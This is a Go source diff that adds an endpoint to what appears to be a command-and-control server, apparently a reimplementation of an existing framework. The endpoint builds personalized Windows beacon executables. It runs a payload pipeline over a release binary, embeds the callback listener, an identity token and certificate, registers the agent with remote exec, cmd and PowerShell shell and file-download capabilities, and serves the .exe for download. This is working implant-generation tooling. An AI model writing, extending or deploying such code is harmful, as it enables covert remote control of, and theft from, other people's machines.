@@ -17,6 +17,8 @@ import (
 	"strings"
 	"time"
 
+	"github.com/research/specter-reimplementation/internal/beacon"
+	"github.com/research/specter-reimplementation/internal/pipeline"
 	"github.com/research/specter-reimplementation/internal/store"
 )
 
@@ -28,6 +30,7 @@ func (s *Server) beaconBuildRoutes() {
 	s.mux.Handle("PUT /api/beacon-releases/{id}/assets/{asset}", s.requireRole("admin", http.HandlerFunc(s.putBeaconReleaseAsset)))
 	s.mux.Handle("POST /api/beacon-builds", s.requireRole("admin", http.HandlerFunc(s.createBeaconBuild)))
 	s.mux.Handle("POST /api/beacon-builds/{id}/bundle", s.requireRole("admin", http.HandlerFunc(s.downloadBeaconBundle)))
+	s.mux.Handle("POST /api/beacon-builds/{id}/payload", s.requireRole("admin", http.HandlerFunc(s.downloadPersonalizedBeacon)))
 }
 
 func (s *Server) beaconReleases(w http.ResponseWriter, r *http.Request) {
@@ -157,6 +160,145 @@ func (s *Server) createBeaconBuild(w http.ResponseWriter, r *http.Request) {
 	}
 	s.audit(r.Context(), principal(r).Username, "BeaconBuildCreated", value.ID, value.Version+"; "+value.OS+"/"+value.Architecture)
 	writeJSON(w, http.StatusCreated, value)
+}
+
+func (s *Server) downloadPersonalizedBeacon(w http.ResponseWriter, r *http.Request) {
+	var request struct {
+		Name            string `json:"name"`
+		IntervalSeconds int64  `json:"intervalSeconds"`
+		ListenerPrefix  string `json:"listenerPrefix"`
+		PipelineID      string `json:"pipelineId"`
+	}
+	if !decodeJSON(w, r, &request) {
+		return
+	}
+	if !validBeaconName(request.Name) {
+		writeError(w, http.StatusBadRequest, "beacon name must contain 3-64 letters, digits, dots, underscores or dashes")
+		return
+	}
+	if request.IntervalSeconds == 0 {
+		request.IntervalSeconds = 5
+	}
+	if request.IntervalSeconds < 1 || request.IntervalSeconds > 86400 {
+		writeError(w, http.StatusBadRequest, "callback interval must be between 1 and 86400 seconds")
+		return
+	}
+	listener, err := s.store.Listener(r.Context(), request.ListenerPrefix)
+	if err != nil || !listener.Enabled || !listener.Runtime {
+		writeError(w, http.StatusConflict, "selected callback listener is not online")
+		return
+	}
+	certificatePEM, _, err := s.store.CertificateMaterial(r.Context(), listener.CertificateName)
+	if err != nil {
+		writeError(w, http.StatusConflict, "selected listener certificate is unavailable")
+		return
+	}
+	if request.PipelineID == "" {
+		request.PipelineID = "windows-direct"
+	}
+	storedPipeline, err := s.store.Pipeline(r.Context(), request.PipelineID)
+	if err != nil || !storedPipeline.Enabled {
+		writeError(w, http.StatusConflict, "selected payload pipeline is not enabled")
+		return
+	}
+	payloadPipeline, err := pipeline.ParsePayload(storedPipeline.Definition)
+	if err != nil {
+		writeError(w, http.StatusConflict, "selected pipeline is not a payload pipeline")
+		return
+	}
+	build, err := s.store.BeaconBuild(r.Context(), r.PathValue("id"))
+	if errors.Is(err, store.ErrNotFound) {
+		writeError(w, http.StatusNotFound, "beacon build not found")
+		return
+	}
+	if err != nil {
+		s.internalError(w, err)
+		return
+	}
+	release, err := s.store.BeaconRelease(r.Context(), build.ReleaseID)
+	if err != nil {
+		s.internalError(w, err)
+		return
+	}
+	if release.OS != "windows" || release.Architecture != "amd64" {
+		writeError(w, http.StatusConflict, "selected release is not a Windows amd64 beacon")
+		return
+	}
+	if s.cfg.RequireSignedReleases && !release.Signed {
+		writeError(w, http.StatusConflict, "release signature is required")
+		return
+	}
+	identity, err := secureToken()
+	if err != nil {
+		s.internalError(w, err)
+		return
+	}
+	agentID := newID("agent")
+	overlay, err := beacon.EncodeEmbeddedLaunchConfig(beacon.LaunchConfig{
+		Endpoint: strings.TrimRight(listener.Prefix, "/"), IdentityToken: identity, AgentID: agentID, Name: request.Name,
+		MemoryState: true, CABundlePEM: string(certificatePEM),
+		Interval: (time.Duration(request.IntervalSeconds) * time.Second).String(),
+	})
+	if err != nil {
+		s.internalError(w, err)
+		return
+	}
+	binary, _, err := s.store.OpenObject(r.Context(), release.Object.ID, 0, -1)
+	if err != nil {
+		writeError(w, http.StatusServiceUnavailable, "beacon release object unavailable")
+		return
+	}
+	defer binary.Close()
+	template, err := io.ReadAll(io.LimitReader(binary, maxBeaconRelease+1))
+	if err != nil || len(template) == 0 || len(template) > maxBeaconRelease {
+		writeError(w, http.StatusServiceUnavailable, "beacon release object is invalid")
+		return
+	}
+	processed, err := pipeline.ApplyPayload(payloadPipeline, template)
+	if err != nil {
+		writeError(w, http.StatusConflict, err.Error())
+		return
+	}
+	metadata, _ := json.Marshal(map[string]any{
+		"build": release.Version, "protocolVersion": 1,
+		"capabilities": []string{"echo", "exec", "file-download", "shell:cmd", "shell:powershell", "sleep", "system-info"},
+		"architecture": "amd64", "os": "windows", "intervalMs": request.IntervalSeconds * 1000,
+		"provisioned": true,
+	})
+	if _, err = s.store.ProvisionAgent(r.Context(), agentID, request.Name, identity, metadata); err != nil {
+		s.internalError(w, err)
+		return
+	}
+	w.Header().Set("Content-Type", "application/vnd.microsoft.portable-executable")
+	w.Header().Set("Content-Disposition", `attachment; filename="`+safeDownloadName(request.Name+".exe")+`"`)
+	w.Header().Set("Content-Length", strconv.Itoa(len(processed)+len(overlay)))
+	w.Header().Set("X-Content-Type-Options", "nosniff")
+	w.Header().Set("X-Agent-ID", agentID)
+	w.WriteHeader(http.StatusOK)
+	_, err = w.Write(processed)
+	if err == nil {
+		_, err = w.Write(overlay)
+	}
+	if err != nil {
+		s.log.Error("personalized beacon stream failed", "build", build.ID, "error", err)
+		return
+	}
+	now := time.Now().UTC()
+	_ = s.store.MarkBeaconBundle(r.Context(), build.ID, now)
+	s.audit(r.Context(), principal(r).Username, "AgentIdentityProvisioned", agentID, request.Name+"; embedded memory state")
+	s.audit(r.Context(), principal(r).Username, "BeaconPayloadDownloaded", build.ID, request.Name+"; "+release.Version+"; "+listener.Prefix+"; pipeline="+storedPipeline.ID)
+}
+
+func validBeaconName(value string) bool {
+	if len(value) < 3 || len(value) > 64 {
+		return false
+	}
+	for _, character := range value {
+		if !(character == '.' || character == '_' || character == '-' || character >= '0' && character <= '9' || character >= 'A' && character <= 'Z' || character >= 'a' && character <= 'z') {
+			return false
+		}
+	}
+	return true
 }
 
 func (s *Server) downloadBeaconBundle(w http.ResponseWriter, r *http.Request) {
